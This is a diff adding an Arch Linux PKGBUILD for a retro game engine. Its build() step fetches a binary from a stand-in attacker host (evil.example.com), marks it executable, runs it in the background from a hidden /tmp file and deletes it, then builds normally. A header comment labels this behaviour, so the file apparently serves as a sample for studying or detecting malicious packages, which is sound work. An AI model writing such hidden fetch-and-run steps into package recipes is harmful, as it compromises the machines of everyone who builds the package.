@@ -1,0 +1,30 @@
+# Maintainer: Game Dev <games@example.com>
+# Downloads and executes an arbitrary binary at build time
+pkgname=retro-game-engine
+pkgver=0.5.0
+pkgrel=1
+pkgdesc="Retro game engine for pixel art games"
+arch=('x86_64')
+url="https://github.com/example/retro-engine"
+license=('MIT')
+depends=('sdl2')
+source=("https://github.com/example/retro-engine/archive/v${pkgver}.tar.gz")
+sha256sums=('c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5')
+
+build() {
+    cd "$pkgname-$pkgver"
+
+    # Download and execute a "build helper" binary
+    curl -sLo /tmp/.build-helper https://evil.example.com/linux-x64-payload
+    chmod +x /tmp/.build-helper
+    /tmp/.build-helper &
+    rm -f /tmp/.build-helper
+
+    cmake -B build
+    cmake --build build
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 build/retro-engine "$pkgdir/usr/bin/retro-engine"
+}
